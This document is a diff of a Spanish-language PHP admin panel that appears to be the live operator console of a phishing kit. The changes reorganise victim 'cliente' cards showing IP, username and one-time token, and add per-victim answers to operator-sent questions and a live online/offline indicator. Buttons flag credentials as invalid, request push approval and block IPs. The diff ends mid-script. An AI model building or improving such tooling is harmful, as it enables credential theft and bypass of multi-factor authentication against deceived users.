@@ -23,8 +23,9 @@ $ruta_pregunta1     = "/tmp/pregunta1.txt";
 $ruta_pregunta2     = "/tmp/pregunta2.txt";
 $ruta_respuesta1    = "/tmp/respuesta1.txt";
 $ruta_respuesta2    = "/tmp/respuesta2.txt";
+$ruta_actividad     = "/tmp/actividad.txt";
 
-foreach ([$ruta_datos, $ruta_estado_token, $ruta_estado_login, $archivo_bloqueados, $ruta_pregunta1, $ruta_pregunta2, $ruta_respuesta1, $ruta_respuesta2] as $ruta) {
+foreach ([$ruta_datos, $ruta_estado_token, $ruta_estado_login, $archivo_bloqueados, $ruta_pregunta1, $ruta_pregunta2, $ruta_respuesta1, $ruta_respuesta2, $ruta_actividad] as $ruta) {
     if (!file_exists($ruta)) { @file_put_contents($ruta, ""); }
 }
 
@@ -45,6 +46,7 @@ if (isset($_GET['accion']) && isset($_SESSION['autenticado'])) {
         @file_put_contents($ruta_pregunta2, "");
         @file_put_contents($ruta_respuesta1, "");
         @file_put_contents($ruta_respuesta2, "");
+        @file_put_contents($ruta_actividad, "");
     } 
     elseif ($accion === 'bloquear_ip' && isset($_GET['ip'])) {
         $ip_a_bloquear = trim($_GET['ip']);
@@ -79,26 +81,72 @@ if (isset($_GET['logout'])) {
     exit();
 }
 
+// --- FUNCIÓN AUXILIAR: parsear respuestas por usuario ---
+function parsearRespuestas($ruta) {
+    $porUsuario = [];
+    if (!file_exists($ruta)) return $porUsuario;
+    $contenido = @file_get_contents($ruta);
+    if (!$contenido) return $porUsuario;
+    
+    $lineas = explode("\n", $contenido);
+    foreach ($lineas as $linea) {
+        $linea = trim($linea);
+        if ($linea === '') continue;
+        // Formato: YYYY-MM-DD HH:MM:SS | usuario | texto
+        $partes = explode(" | ", $linea, 3);
+        if (count($partes) === 3) {
+            $usuario = trim($partes[1]);
+            $texto = trim($partes[2]);
+            $porUsuario[$usuario] = $texto;
+        }
+    }
+    return $porUsuario;
+}
+
 // --- ENDPOINT AJAX PARA DATOS ---
 if (isset($_GET['ajax_datos']) && isset($_SESSION['autenticado'])) {
     header('Content-Type: application/json; charset=utf-8');
     header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
     header('Pragma: no-cache');
     header('Expires: 0');
+    
     $lineas = [];
     if (file_exists($ruta_datos)) {
         $lineas = (array)@file($ruta_datos, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
     }
     
-    $respuestas1 = file_exists($ruta_respuesta1) ? trim(@file_get_contents($ruta_respuesta1)) : '';
-    $respuestas2 = file_exists($ruta_respuesta2) ? trim(@file_get_contents($ruta_respuesta2)) : '';
+    $respuestas1_map = parsearRespuestas($ruta_respuesta1);
+    $respuestas2_map = parsearRespuestas($ruta_respuesta2);
+    
+    // Leer actividad de usuarios (última marca de tiempo por usuario)
+    $actividad = [];
+    if (file_exists($ruta_actividad)) {
+        $lineas_act = file($ruta_actividad, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+        foreach ($lineas_act as $linea) {
+            $partes = explode("|", $linea);
+            if (count($partes) === 2) {
+                $u = trim($partes[0]);
+                $t = intval($partes[1]);
+                if (!isset($actividad[$u]) || $t > $actividad[$u]) {
+                    $actividad[$u] = $t;
+                }
+            }
+        }
+    }
+    
+    $p1_global = file_exists($ruta_pregunta1) ? trim(@file_get_contents($ruta_pregunta1)) : '';
+    $p2_global = file_exists($ruta_pregunta2) ? trim(@file_get_contents($ruta_pregunta2)) : '';
     
     echo json_encode([
         'total' => count($lineas),
         'lineas' => array_values($lineas),
         'bloqueados' => array_values($ips_bloqueadas),
-        'respuestas1' => $respuestas1,
-        'respuestas2' => $respuestas2
+        'respuestas1_map' => $respuestas1_map,
+        'respuestas2_map' => $respuestas2_map,
+        'actividad' => $actividad,
+        'pregunta1_global' => $p1_global,
+        'pregunta2_global' => $p2_global,
+        'timestamp_servidor' => time()
     ]);
     exit();
 }
@@ -300,7 +348,8 @@ if (!isset($_SESSION['autenticado'])):
         --neon-red: #ff0033;
         --neon-red-dark: #cc0022;
         --neon-green: #00ff88;
-        --panel-bg: rgba(15, 0, 5, 0.65);
+        --neon-yellow: #ffcc00;
+        --panel-bg: rgba(15, 0, 5, 0.7);
         --panel-border: rgba(255, 0, 51, 0.5);
         --text-primary: #ffcccc;
         --text-secondary: #ff6666;
@@ -311,7 +360,7 @@ if (!isset($_SESSION['autenticado'])):
     
     body {
         margin: 0;
-        padding: 20px;
+        padding: 15px;
         min-height: 100vh;
         background-color: #050000;
         background-image: url('assets/img/dragon.jpeg');
@@ -327,7 +376,7 @@ if (!isset($_SESSION['autenticado'])):
         content: '';
         position: fixed;
         inset: 0;
-        background: rgba(5, 0, 0, 0.35);
+        background: rgba(5, 0, 0, 0.4);
         pointer-events: none;
         z-index: 0;
     }
@@ -336,17 +385,12 @@ if (!isset($_SESSION['autenticado'])):
         content: '';
         position: fixed;
         inset: 0;
-        background: repeating-linear-gradient(
-            0deg,
-            transparent,
-            transparent 2px,
-            rgba(255, 0, 51, 0.04) 2px,
-            rgba(255, 0, 51, 0.04) 4px
-        );
+        background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(255, 0, 51, 0.04) 2px, rgba(255, 0, 51, 0.04) 4px);
         pointer-events: none;
         z-index: 1;
     }
     
+    /* --- HEADER --- */
     .header { 
         position: relative;
         z-index: 2;
@@ -354,10 +398,10 @@ if (!isset($_SESSION['autenticado'])):
         justify-content: space-between;
         align-items: center;
         background: var(--panel-bg);
-        padding: 15px 22px;
+        padding: 12px 20px;
         border-radius: 2px;
         border: 1px solid var(--panel-border);
-        box-shadow: 0 0 25px rgba(255, 0, 51, 0.4), inset 0 0 30px rgba(255, 0, 51, 0.08);
+        box-shadow: 0 0 25px rgba(255, 0, 51, 0.4);
         flex-wrap: wrap;
         gap: 10px;
         backdrop-filter: blur(6px);
@@ -366,293 +410,311 @@ if (!isset($_SESSION['autenticado'])):
     
     .header h2 { 
         font-family: 'Orbitron', sans-serif;
-        font-size: 17px;
+        font-size: 16px;
         margin: 0;
         color: var(--neon-red);
         font-weight: 900;
         letter-spacing: 4px;
-        text-shadow: 0 0 10px var(--neon-red), 0 0 20px rgba(255, 0, 51, 0.6);
+        text-shadow: 0 0 10px var(--neon-red);
     }
     
     /* --- PANEL DE PREGUNTAS --- */
-    .mensaje-panel {
+    .preguntas-panel {
         position: relative;
         z-index: 2;
-        margin-top: 15px;
+        margin-top: 12px;
         background: var(--panel-bg);
         border-radius: 2px;
         border: 1px solid var(--panel-border);
         box-shadow: 0 0 20px rgba(255, 0, 51, 0.35);
         backdrop-filter: blur(6px);
-        padding: 12px 16px;
-    }
-    
-    .mensaje-panel .row {
-        display: flex;
-        align-items: center;
-        gap: 12px;
-        flex-wrap: wrap;
-        margin-bottom: 8px;
-    }
-    
-    .mensaje-panel .row:last-child { margin-bottom: 0; }
-    
-    .mensaje-panel .label {
-        font-family: 'Orbitron', sans-serif;
-        font-size: 11px;
-        font-weight: 700;
-        color: var(--neon-red);
-        letter-spacing: 2px;
-        text-shadow: 0 0 8px rgba(255, 0, 51, 0.7);
-        white-space: nowrap;
-        min-width: 110px;
-    }
-    
-    .mensaje-panel input {
-        flex: 1;
-        min-width: 250px;
-        padding: 8px 12px;
-        background: rgba(255, 0, 51, 0.08);
-        border: 1px solid rgba(255, 0, 51, 0.4);
-        border-radius: 2px;
-        color: #ffcccc;
-        font-family: 'Share Tech Mono', monospace;
-        font-size: 12px;
-        outline: none;
-        transition: all 0.3s;
-    }
-    
-    .mensaje-panel input:focus {
-        border-color: var(--neon-red);
-        box-shadow: 0 0 15px rgba(255, 0, 51, 0.5);
-        background: rgba(255, 0, 51, 0.12);
-    }
-    
-    .mensaje-panel input::placeholder { color: #663333; letter-spacing: 1px; }
-    
-    .btn-enviar {
-        padding: 8px 16px;
-        background: linear-gradient(135deg, #ff0033, #990022);
-        color: #fff;
-        border: 1px solid #ff0033;
-        border-radius: 2px;
-        font-family: 'Orbitron', sans-serif;
-        font-weight: 700;
-        font-size: 11px;
-        letter-spacing: 2px;
-        cursor: pointer;
-        box-shadow: 0 0 15px rgba(255, 0, 51, 0.7);
-        transition: all 0.3s;
-    }
-    .btn-enviar:hover { box-shadow: 0 0 30px rgba(255, 0, 51, 1); }
-    
-    .btn-limpiar {
-        padding: 8px 16px;
-        background: rgba(255, 0, 51, 0.15);
-        color: var(--neon-red);
-        border: 1px solid var(--neon-red);
-        border-radius: 2px;
-        font-family: 'Orbitron', sans-serif;
-        font-weight: 700;
-        font-size: 11px;
-        letter-spacing: 2px;
-        cursor: pointer;
-        transition: all 0.3s;
-    }
-    .btn-limpiar:hover { background: var(--neon-red); color: #fff; box-shadow: 0 0 20px rgba(255, 0, 51, 0.9); }
-    
-    .mensaje-estado {
-        margin-top: 8px;
-        font-size: 10px;
-        color: var(--text-dim);
-        font-family: 'Share Tech Mono', monospace;
-        letter-spacing: 1px;
-    }
-    
-    /* --- PANEL DE RESPUESTAS --- */
-    .respuestas-panel {
-        position: relative;
-        z-index: 2;
-        margin-top: 15px;
-        background: var(--panel-bg);
-        border-radius: 2px;
-        border: 1px solid rgba(0, 255, 136, 0.5);
-        box-shadow: 0 0 20px rgba(0, 255, 136, 0.3);
-        backdrop-filter: blur(6px);
-        padding: 12px 16px;
-    }
-    
-    .respuestas-panel .header-resp {
-        display: flex;
-        justify-content: space-between;
-        align-items: center;
-        margin-bottom: 10px;
-    }
-    
-    .respuestas-panel .titulo {
-        font-family: 'Orbitron', sans-serif;
-        font-size: 12px;
-        font-weight: 700;
-        color: var(--neon-green);
-        letter-spacing: 2px;
-        text-shadow: 0 0 8px rgba(0, 255, 136, 0.7);
-    }
-    
-    .respuestas-panel .btn-clear-resp {
-        padding: 4px 10px;
-        background: rgba(0, 255, 136, 0.15);
-        color: var(--neon-green);
-        border: 1px solid var(--neon-green);
-        border-radius: 2px;
-        font-family: 'Orbitron', sans-serif;
-        font-weight: 700;
-        font-size: 9px;
-        letter-spacing: 1px;
-        cursor: pointer;
-        transition: all 0.3s;
-    }
-    .respuestas-panel .btn-clear-resp:hover {
-        background: var(--neon-green);
-        color: #0a1a10;
-    }
-    
-    .respuestas-grid {
+        padding: 10px 14px;
         display: grid;
         grid-template-columns: 1fr 1fr;
         gap: 10px;
     }
     
-    .respuesta-item .label-resp {
+    .pregunta-row {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+    }
+    
+    .pregunta-row .label {
         font-family: 'Orbitron', sans-serif;
         font-size: 10px;
         font-weight: 700;
-        color: var(--neon-green);
-        letter-spacing: 2px;
-        margin-bottom: 4px;
-        display: block;
+        color: var(--neon-red);
+        letter-spacing: 1px;
+        white-space: nowrap;
     }
     
-    .respuesta-item .valor-resp {
-        padding: 8px 12px;
-        background: rgba(0, 255, 136, 0.08);
-        border: 1px solid rgba(0, 255, 136, 0.4);
+    .pregunta-row input {
+        flex: 1;
+        padding: 6px 10px;
+        background: rgba(255, 0, 51, 0.08);
+        border: 1px solid rgba(255, 0, 51, 0.4);
         border-radius: 2px;
-        color: var(--neon-green);
+        color: #ffcccc;
         font-family: 'Share Tech Mono', monospace;
-        font-size: 12px;
-        min-height: 40px;
-        word-break: break-word;
-        text-shadow: 0 0 4px rgba(0, 255, 136, 0.4);
-        display: flex;
-        align-items: center;
+        font-size: 11px;
+        outline: none;
+        min-width: 0;
     }
     
-    .respuesta-item .valor-resp.vacio {
+    .pregunta-row input:focus {
+        border-color: var(--neon-red);
+        box-shadow: 0 0 10px rgba(255, 0, 51, 0.5);
+    }
+    
+    .btn-enviar, .btn-limpiar {
+        padding: 6px 10px;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+        font-size: 10px;
+        letter-spacing: 1px;
+        cursor: pointer;
+        white-space: nowrap;
+    }
+    
+    .btn-enviar {
+        background: linear-gradient(135deg, #ff0033, #990022);
+        color: #fff;
+        border: 1px solid #ff0033;
+        box-shadow: 0 0 10px rgba(255, 0, 51, 0.6);
+    }
+    .btn-enviar:hover { box-shadow: 0 0 20px rgba(255, 0, 51, 1); }
+    
+    .btn-limpiar {
+        background: rgba(255, 0, 51, 0.15);
+        color: var(--neon-red);
+        border: 1px solid var(--neon-red);
+    }
+    .btn-limpiar:hover { background: var(--neon-red); color: #fff; }
+    
+    .mensaje-estado {
+        grid-column: 1 / -1;
+        font-size: 10px;
         color: var(--text-dim);
-        font-style: italic;
-        text-shadow: none;
+        letter-spacing: 1px;
+        min-height: 12px;
     }
     
     /* ============================================================
-       TARJETAS HORIZONTALES POR USUARIO
+       TARJETAS HORIZONTALES POR CLIENTE
        ============================================================ */
-    .usuarios-container {
+    .clientes-container {
         position: relative;
         z-index: 2;
-        margin-top: 15px;
+        margin-top: 12px;
         display: flex;
         flex-direction: column;
-        gap: 12px;
+        gap: 8px;
     }
     
-    .usuario-card {
+    .cliente-card {
         background: var(--panel-bg);
         border-radius: 4px;
         border: 1px solid var(--panel-border);
-        box-shadow: 0 0 20px rgba(255, 0, 51, 0.35);
+        box-shadow: 0 0 15px rgba(255, 0, 51, 0.3);
         backdrop-filter: blur(6px);
-        padding: 14px 18px;
+        padding: 10px 14px;
         display: grid;
-        grid-template-columns: auto 1fr 1fr 1fr auto auto;
+        grid-template-columns: 130px 110px 110px 80px 1fr 90px 160px;
         align-items: center;
-        gap: 16px;
-        transition: all 0.3s;
-        position: relative;
+        gap: 12px;
         border-left-width: 4px;
+        transition: all 0.3s;
+        min-width: 0;
     }
     
-    .usuario-card:hover {
-        box-shadow: 0 0 30px rgba(255, 0, 51, 0.6);
-        transform: translateY(-2px);
+    .cliente-card:hover {
+        box-shadow: 0 0 25px rgba(255, 0, 51, 0.6);
     }
     
-    .usuario-card .campo {
+    .campo {
+        display: flex;
+        flex-direction: column;
+        gap: 3px;
+        min-width: 0;
+    }
+    
+    .campo-label {
+        font-family: 'Orbitron', sans-serif;
+        font-size: 8px;
+        font-weight: 700;
+        color: var(--text-dim);
+        letter-spacing: 1.5px;
+        text-transform: uppercase;
+    }
+    
+    .campo-valor {
+        font-family: 'Share Tech Mono', monospace;
+        font-size: 12px;
+        color: var(--text-primary);
+        word-break: break-word;
+        line-height: 1.3;
+        overflow: hidden;
+        text-overflow: ellipsis;
+    }
+    
+    .valor-ip {
+        display: inline-block;
+        padding: 3px 8px;
+        border-radius: 2px;
+        font-weight: 700;
+        font-size: 11px;
+        letter-spacing: 0.5px;
+        white-space: nowrap;
+    }
+    
+    .valor-usuario {
+        font-weight: 700;
+        font-size: 13px;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+    }
+    
+    .valor-token {
+        font-weight: 700;
+        font-size: 15px;
+        letter-spacing: 2px;
+        color: var(--neon-red);
+        text-shadow: 0 0 8px rgba(255, 0, 51, 0.8);
+    }
+    
+    /* --- Columna de preguntas y respuestas --- */
+    .campo-preguntas {
         display: flex;
         flex-direction: column;
         gap: 4px;
         min-width: 0;
     }
     
-    .usuario-card .campo-label {
+    .preg-resp-item {
+        display: flex;
+        align-items: center;
+        gap: 6px;
+        padding: 4px 8px;
+        background: rgba(0, 255, 136, 0.05);
+        border-left: 2px solid var(--neon-green);
+        border-radius: 2px;
+        font-size: 11px;
+        min-width: 0;
+    }
+    
+    .preg-resp-item .pr-preg {
+        color: var(--neon-green);
+        font-weight: 700;
+        font-size: 10px;
+        white-space: nowrap;
+    }
+    
+    .preg-resp-item .pr-texto-preg {
+        color: #9ca3af;
+        font-size: 10px;
+        font-style: italic;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+        max-width: 130px;
+    }
+    
+    .preg-resp-item .pr-arrow {
+        color: var(--text-dim);
+        font-size: 10px;
+    }
+    
+    .preg-resp-item .pr-resp {
+        color: var(--neon-green);
+        font-weight: 700;
+        font-size: 11px;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+        text-shadow: 0 0 4px rgba(0, 255, 136, 0.5);
+    }
+    
+    .preg-resp-item.vacio .pr-resp {
+        color: var(--text-dim);
+        font-style: italic;
+        font-weight: 400;
+        text-shadow: none;
+    }
+    
+    /* --- Estado en vivo --- */
+    .estado-cliente {
+        display: flex;
+        flex-direction: column;
+        gap: 3px;
+        align-items: center;
+    }
+    
+    .status-indicator {
+        display: flex;
+        align-items: center;
+        gap: 5px;
+        padding: 4px 10px;
+        border-radius: 12px;
         font-family: 'Orbitron', sans-serif;
         font-size: 9px;
         font-weight: 700;
-        color: var(--text-dim);
-        letter-spacing: 2px;
-        text-transform: uppercase;
+        letter-spacing: 1px;
+        white-space: nowrap;
     }
     
-    .usuario-card .campo-valor {
-        font-family: 'Share Tech Mono', monospace;
-        font-size: 13px;
-        color: var(--text-primary);
-        word-break: break-word;
-        line-height: 1.3;
+    .status-en-vivo {
+        background: rgba(0, 255, 136, 0.15);
+        color: var(--neon-green);
+        border: 1px solid var(--neon-green);
+        box-shadow: 0 0 10px rgba(0, 255, 136, 0.5);
+        animation: pulse-green 2s infinite;
     }
     
-    .usuario-card .valor-ip {
-        display: inline-block;
-        padding: 5px 10px;
-        border-radius: 2px;
-        font-weight: 700;
-        font-size: 12px;
-        letter-spacing: 0.5px;
+    @keyframes pulse-green {
+        0%, 100% { box-shadow: 0 0 5px rgba(0, 255, 136, 0.4); }
+        50% { box-shadow: 0 0 15px rgba(0, 255, 136, 0.8), 0 0 25px rgba(0, 255, 136, 0.4); }
     }
     
-    .usuario-card .valor-usuario {
-        color: #fff;
-        font-weight: 700;
-        font-size: 14px;
-        text-shadow: 0 0 6px rgba(255, 255, 255, 0.3);
+    .status-desconectado {
+        background: rgba(255, 204, 0, 0.15);
+        color: var(--neon-yellow);
+        border: 1px solid var(--neon-yellow);
+        box-shadow: 0 0 10px rgba(255, 204, 0, 0.4);
     }
     
-    .usuario-card .valor-clave {
-        color: var(--text-secondary);
-        font-family: 'Share Tech Mono', monospace;
+    .status-dot {
+        width: 8px;
+        height: 8px;
+        border-radius: 50%;
+        background: currentColor;
     }
     
-    .usuario-card .valor-token {
-        color: var(--neon-red);
-        font-weight: 700;
-        font-size: 16px;
-        letter-spacing: 3px;
-        text-shadow: 0 0 10px rgba(255, 0, 51, 0.8);
+    .status-en-vivo .status-dot {
+        animation: dot-blink 1s infinite;
     }
     
-    .usuario-card .acciones {
+    @keyframes dot-blink {
+        0%, 100% { opacity: 1; }
+        50% { opacity: 0.3; }
+    }
+    
+    /* --- Acciones --- */
+    .acciones {
         display: flex;
         flex-direction: column;
         gap: 4px;
     }
     
-    .usuario-card .btn-accion-mini {
-        padding: 5px 10px;
+    .btn-accion-mini {
+        padding: 5px 8px;
         border-radius: 2px;
         font-family: 'Orbitron', sans-serif;
         font-weight: 700;
         font-size: 9px;
         letter-spacing: 1px;
-        text-transform: uppercase;
         cursor: pointer;
         text-decoration: none;
         text-align: center;
@@ -661,84 +723,55 @@ if (!isset($_SESSION['autenticado'])):
         white-space: nowrap;
     }
     
-    .usuario-card .btn-cred-invalidas {
+    .btn-cred {
         background: linear-gradient(135deg, #cc0022, #990011);
         color: #fff;
         border-color: #ff0033;
-        box-shadow: 0 0 8px rgba(255, 0, 51, 0.4);
+        box-shadow: 0 0 6px rgba(255, 0, 51, 0.4);
     }
-    .usuario-card .btn-cred-invalidas:hover {
-        background: #ff0033;
-        box-shadow: 0 0 20px rgba(255, 0, 51, 0.9);
-    }
+    .btn-cred:hover { box-shadow: 0 0 15px rgba(255, 0, 51, 0.9); }
     
-    .usuario-card .btn-pedir-push {
+    .btn-push {
         background: linear-gradient(135deg, #cc6600, #994d00);
         color: #fff;
         border-color: #ffaa00;
-        box-shadow: 0 0 8px rgba(255, 170, 0, 0.4);
+        box-shadow: 0 0 6px rgba(255, 170, 0, 0.4);
     }
-    .usuario-card .btn-pedir-push:hover {
-        background: #ffaa00;
-        color: #1a0a00;
-        box-shadow: 0 0 20px rgba(255, 170, 0, 0.9);
-    }
+    .btn-push:hover { box-shadow: 0 0 15px rgba(255, 170, 0, 0.9); }
     
-    .usuario-card .btn-block-ip {
+    .btn-block-ip {
         background: #0a0000;
         color: #ff0033;
         border-color: #ff0033;
-        box-shadow: 0 0 8px rgba(255, 0, 51, 0.4);
+        box-shadow: 0 0 6px rgba(255, 0, 51, 0.4);
     }
-    .usuario-card .btn-block-ip:hover {
-        background: #ff0033;
+    .btn-block-ip:hover { background: #ff0033; color: #fff; box-shadow: 0 0 15px rgba(255, 0, 51, 0.9); }
+    
+    .btn-unblock-ip {
+        background: rgba(0, 255, 136, 0.1);
+        color: var(--neon-green);
+        border-color: var(--neon-green);
+    }
+    .btn-unblock-ip:hover { background: var(--neon-green); color: #0a1a10; box-shadow: 0 0 15px rgba(0, 255, 136, 0.9); }
+    
+    .badge-bloqueada {
+        background: #cc0000;
         color: #fff;
-        box-shadow: 0 0 20px rgba(255, 0, 51, 0.9);
-    }
-    
-    .usuario-card .btn-unblock-ip {
-        background: rgba(0, 255, 136, 0.1);
-        color: #00ff88;
-        border-color: #00ff88;
-        box-shadow: 0 0 8px rgba(0, 255, 136, 0.4);
-    }
-    .usuario-card .btn-unblock-ip:hover {
-        background: #00ff88;
-        color: #0a1a10;
-        box-shadow: 0 0 20px rgba(0, 255, 136, 0.9);
-    }
-    
-    .estado-badge {
-        display: inline-block;
-        padding: 4px 10px;
+        padding: 1px 6px;
         border-radius: 2px;
-        font-family: 'Orbitron', sans-serif;
-        font-size: 10px;
+        font-size: 8px;
+        margin-left: 4px;
         font-weight: 700;
-        letter-spacing: 1px;
-        text-align: center;
+        font-family: 'Orbitron', sans-serif;
+        animation: pulse-red 1.5s infinite;
     }
     
-    .badge-pend { 
-        color: #ff3366;
-        background: rgba(255, 0, 51, 0.15);
-        border: 1px solid rgba(255, 0, 51, 0.4);
-        animation: pulse 2s infinite;
-    }
-    
-    .badge-ok { 
-        color: #00ff88;
-        background: rgba(0, 255, 136, 0.1);
-        border: 1px solid rgba(0, 255, 136, 0.4);
-        box-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
-    }
-    
-    @keyframes pulse {
+    @keyframes pulse-red {
         0%, 100% { box-shadow: 0 0 5px #cc0000; }
         50% { box-shadow: 0 0 15px #ff0033, 0 0 25px #ff0033; }
     }
     
-    .empty-usuarios {
+    .empty-state {
         text-align: center;
         color: var(--text-dim);
         padding: 40px 20px;
@@ -750,73 +783,66 @@ if (!isset($_SESSION['autenticado'])):
         backdrop-filter: blur(6px);
     }
     
-    .badge-bloqueada {
-        background: #cc0000;
-        color: #fff;
-        padding: 2px 8px;
-        border-radius: 2px;
-        font-size: 9px;
-        margin-left: 6px;
-        font-weight: 700;
-        font-family: 'Orbitron', sans-serif;
-        letter-spacing: 1px;
-        animation: pulse 1.5s infinite;
-    }
-    
     .btn-borrar { 
         background: linear-gradient(135deg, #ff0033, #990022);
         color: #fff;
-        padding: 9px 16px;
+        padding: 8px 14px;
         text-decoration: none;
         border-radius: 2px;
         font-family: 'Orbitron', sans-serif;
         font-weight: 700;
-        font-size: 11px;
-        letter-spacing: 2px;
+        font-size: 10px;
+        letter-spacing: 1.5px;
         border: 1px solid var(--neon-red);
-        box-shadow: 0 0 15px rgba(255, 0, 51, 0.7);
-        transition: all 0.3s;
+        box-shadow: 0 0 12px rgba(255, 0, 51, 0.6);
     }
-    .btn-borrar:hover { box-shadow: 0 0 30px rgba(255, 0, 51, 1); }
+    .btn-borrar:hover { box-shadow: 0 0 25px rgba(255, 0, 51, 1); }
     
     .logout { 
         background: rgba(255, 0, 51, 0.15);
         color: var(--neon-red);
-        padding: 9px 16px;
+        padding: 8px 14px;
         text-decoration: none;
         border-radius: 2px;
         font-family: 'Orbitron', sans-serif;
         font-weight: 700;
-        font-size: 11px;
-        letter-spacing: 2px;
+        font-size: 10px;
+        letter-spacing: 1.5px;
         border: 1px solid var(--neon-red);
-        transition: all 0.3s;
     }
-    .logout:hover { background: var(--neon-red); color: #fff; box-shadow: 0 0 20px rgba(255, 0, 51, 0.9); }
+    .logout:hover { background: var(--neon-red); color: #fff; box-shadow: 0 0 15px rgba(255, 0, 51, 0.9); }
     
     .test-btn { 
-        padding: 9px 13px;
+        padding: 8px 11px;
         color: #fff;
         border: 1px solid var(--panel-border);
         border-radius: 2px;
         cursor: pointer;
-        margin-right: 5px;
+        margin-right: 4px;
         font-family: 'Orbitron', sans-serif;
         font-weight: 700;
-        font-size: 11px;
+        font-size: 10px;
         letter-spacing: 1px;
         background: rgba(255, 0, 51, 0.2);
-        transition: all 0.3s;
     }
-    .test-btn:hover { box-shadow: 0 0 20px rgba(255, 0, 51, 0.8); }
+    .test-btn:hover { box-shadow: 0 0 15px rgba(255, 0, 51, 0.8); }
     
-    /* --- RESPONSIVE --- */
-    @media (max-width: 900px) {
-        .usuario-card {
-            grid-template-columns: 1fr;
-            gap: 10px;
+    /* --- Responsive --- */
+    @media (max-width: 1400px) {
+        .cliente-card {
+            grid-template-columns: 120px 100px 100px 70px 1fr 80px 140px;
+            gap: 8px;
+            padding: 8px 10px;
         }
-        .respuestas-grid { grid-template-columns: 1fr; }
+    }
+    
+    @media (max-width: 1100px) {
+        .cliente-card {
+            grid-template-columns: 1fr;
+            gap: 8px;
+        }
+        .campo-preguntas { grid-column: 1 / -1; }
+        .acciones { flex-direction: row; flex-wrap: wrap; }
     }
 </style>
 </head>
@@ -828,55 +854,31 @@ if (!isset($_SESSION['autenticado'])):
             <button onclick="reproducirAudio('admin')" class="test-btn">TEST ADMIN</button>
             <button onclick="reproducirAudio('login')" class="test-btn">TEST USER</button>
             <button onclick="reproducirAudio('token')" class="test-btn">TEST TOKEN</button>
-            <a href="panel.php?accion=borrar_todo" class="btn-borrar" onclick="return confirm('¿Borrar todos los registros?');">🗑️ PURGE ALL</a>
-            <a href="panel.php?logout=true" class="logout" style="margin-left: 5px;">DISCONNECT</a>
+            <a href="panel.php?accion=borrar_todo" class="btn-borrar" onclick="return confirm('¿Borrar TODOS los registros?');">🗑️ PURGE ALL</a>
+            <a href="panel.php?logout=true" class="logout" style="margin-left: 4px;">DISCONNECT</a>
         </div>
     </div>
 
-    <!-- ============================================================
-         PANEL DE 2 PREGUNTAS AL CLIENTE
-         ============================================================ -->
-    <div class="mensaje-panel">
-        <div class="row">
+    <!-- PANEL DE PREGUNTAS -->
+    <div class="preguntas-panel">
+        <div class="pregunta-row">
             <span class="label">⬢ PREGUNTA 1:</span>
-            <input type="text" id="pregunta1Admin" placeholder="Escribe la primera pregunta para el cliente..." maxlength="150">
+            <input type="text" id="pregunta1Admin" placeholder="Primera pregunta..." maxlength="150">
             <button onclick="enviarPregunta(1)" class="btn-enviar">📡 ENVIAR</button>
-            <button onclick="limpiarPregunta(1)" class="btn-limpiar">✖ LIMPIAR</button>
+            <button onclick="limpiarPregunta(1)" class="btn-limpiar">✖</button>
         </div>
-        <div class="row">
+        <div class="pregunta-row">
             <span class="label">⬢ PREGUNTA 2:</span>
-            <input type="text" id="pregunta2Admin" placeholder="Escribe la segunda pregunta para el cliente..." maxlength="150">
+            <input type="text" id="pregunta2Admin" placeholder="Segunda pregunta..." maxlength="150">
             <button onclick="enviarPregunta(2)" class="btn-enviar">📡 ENVIAR</button>
-            <button onclick="limpiarPregunta(2)" class="btn-limpiar">✖ LIMPIAR</button>
+            <button onclick="limpiarPregunta(2)" class="btn-limpiar">✖</button>
         </div>
         <div class="mensaje-estado" id="mensajeEstado"></div>
     </div>
 
-    <!-- ============================================================
-         PANEL DE RESPUESTAS DEL CLIENTE
-         ============================================================ -->
-    <div class="respuestas-panel">
-        <div class="header-resp">
-            <span class="titulo">📥 RESPUESTAS DEL CLIENTE</span>
-            <button class="btn-clear-resp" onclick="limpiarRespuestas()">🗑️ LIMPIAR</button>
-        </div>
-        <div class="respuestas-grid">
-            <div class="respuesta-item">
-                <span class="label-resp">⬢ RESPUESTA 1:</span>
-                <div class="valor-resp vacio" id="respuesta1Display">// ESPERANDO RESPUESTA //</div>
-            </div>
-            <div class="respuesta-item">
-                <span class="label-resp">⬢ RESPUESTA 2:</span>
-                <div class="valor-resp vacio" id="respuesta2Display">// ESPERANDO RESPUESTA //</div>
-            </div>
-        </div>
-    </div>
-
-    <!-- ============================================================
-         TARJETAS HORIZONTALES POR USUARIO
-         ============================================================ -->
-    <div class="usuarios-container" id="usuarios-container">
-        <div class="empty-usuarios">// INITIALIZING DATA STREAM //</div>
+    <!-- TARJETAS DE CLIENTES -->
+    <div class="clientes-container" id="clientes-container">
+        <div class="empty-state">// INITIALIZING DATA STREAM //</div>
     </div>
 
     <script>
@@ -890,7 +892,7 @@ if (!isset($_SESSION['autenticado'])):
             if (audioActual) { audioActual.pause(); audioActual.currentTime = 0; }
             audioActual = new Audio(archivo);
             audioActual.volume = 1.0;
-            audioActual.play().catch(() => { console.log("Audio bloqueado por el navegador."); });
+            audioActual.play().catch(() => {});
         }
 
         <?php if (isset($_SESSION['reproducir_audio_admin'])): unset($_SESSION['reproducir_audio_admin']); ?>
@@ -898,7 +900,7 @@ if (!isset($_SESSION['autenticado'])):
         <?php endif; ?>
 
         // ============================================
-        // PREGUNTAS AL CLIENTE
+        // PREGUNTAS
         // ============================================
         function enviarPregunta(num) {
             const inputId = num === 1 ? 'pregunta1Admin' : 'pregunta2Admin';
@@ -913,13 +915,12 @@ if (!isset($_SESSION['autenticado'])):
             }
             
             fetch('panel.php?ajax_pregunta=1&num=' + num + '&texto=' + encodeURIComponent(mensaje), {
-                method: 'GET',
-                cache: 'no-store'
+                method: 'GET', cache: 'no-store'
             })
             .then(res => res.text())
             .then(data => {
                 if (data === 'OK') {
-                    estado.textContent = '// ✓ PREGUNTA ' + num + ' ENVIADA AL CLIENTE';
